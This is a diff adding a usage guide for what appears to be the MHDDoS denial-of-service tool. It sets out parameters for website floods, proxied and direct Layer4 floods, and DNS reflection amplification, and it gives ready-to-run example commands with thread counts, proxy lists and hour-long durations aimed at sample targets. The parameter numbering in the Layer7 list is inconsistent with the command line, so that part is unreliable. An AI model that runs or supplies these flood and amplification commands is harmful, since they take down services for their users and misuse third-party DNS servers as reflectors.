@@ -1,0 +1,68 @@
+*Parametros
+Layer7:*
+
+python3 start.py <1=method> <2=url> <3=socks_type> <4=threads> <5=proxylist> <6=rpc> <7=duration> <8=debug=optional>
+
+1: Method (type of attack)
+2: Target URL or IP Address
+3: Proxy Version (Proxy Usage)
+5: Proxy File (Proxy File Format)
+4: Number of threads to use (Multi Threading)
+5: RPC (Requests pre connection)
+6: Duration (Time to finish attack in seconds)
+7: Debug Mode (Optional)
+Layer4 Noraml:
+
+python3 start.py <1=method> <2=ip:port> <3=threads> <4=duration> <5=debug=optional>
+
+1: Method (type of attack)
+2: Target URL or IP Address
+3: Number of threads to use (Multi Threading)
+4: Duration (Time to finish attack in seconds)
+5: Debug Mode (Optional - What is debug mode)
+Layer4 Proxied:
+
+python3 start.py <1=method> <2=ip:port> <3=threads> <4=duration> <5=socks_type> <6=proxylist> <7=debug=optional>
+
+1: Method (type of attack)
+2: Target URL or IP Address
+3: Number of threads to use (Multi Threading)
+4: Duration (Time to finish attack in seconds)
+5: Proxy Version (Proxy Usage)
+6: Proxy File (Proxy File Format)
+7: Debug Mode (Optional)
+Layer4 Amplification:
+
+python3 MHDDoS/start.py <1=method> <2=ip:port> <3=threads> <4=duration> <5=refelector file> <6=debug=optional>
+
+1: Method (type of attack)
+2: Target URL or IP Address
+3: Number of threads to use (Multi Threading)
+4: Duration (Time to finish attack in seconds)
+5: Reflectors File (Reflectors File)
+6: Debug Mode (Optional)
+*Examples
+Layer7 (Website):*
+<pre><code># Running bypass attack from 101 threads, 
+# with socks 5, 100 requests per proxy (connection), for 3600 seconds  
+python start.py bypass https://example.com 5 101 socks5.txt 100 3600
+# Running bomb attack from 50 threads (be careful must be < 300)
+# with all proxies (0), 100 requests per proxy (connection), for 3600 seconds
+python start.py bomb https://example.com 0 50 proxy.txt 100 3600</code></pre>
+*Layer4 (Server/Home):*
+<pre><code># Running udp attack from 1 threads, for 3600 seconds  
+python start.py udp 1.1.1.1:53 1 3600
+# Running dns attack from 100 threads, for 3600 seconds  
+# with reflector servers from dns.txt, for 3600 seconds  
+python start.py dns 1.1.1.1:53 100 3600 dns.txt
+# Running minecraft attack from 1000 threads
+# with socks 5, for 3600 seconds  
+python start.py minecraft 1.1.1.1:53 1000 3600 5 socks5.txt</code></pre>
+<pre><code>Debug Mode (Log Attack status):
+python start.py bypass https://example.com 5 1000 socks5.txt 100 100 true
+python start.py udp 1.1.1.1:53 1 100 true
+python start.py dns 1.1.1.1:53 1 100 dns.txt true
+python start.py minecraft 1.1.1.1:53 1 100 5 socks5.txt true
+Tools/Help:
+python start.py tools
+python start.py help</code></pre>
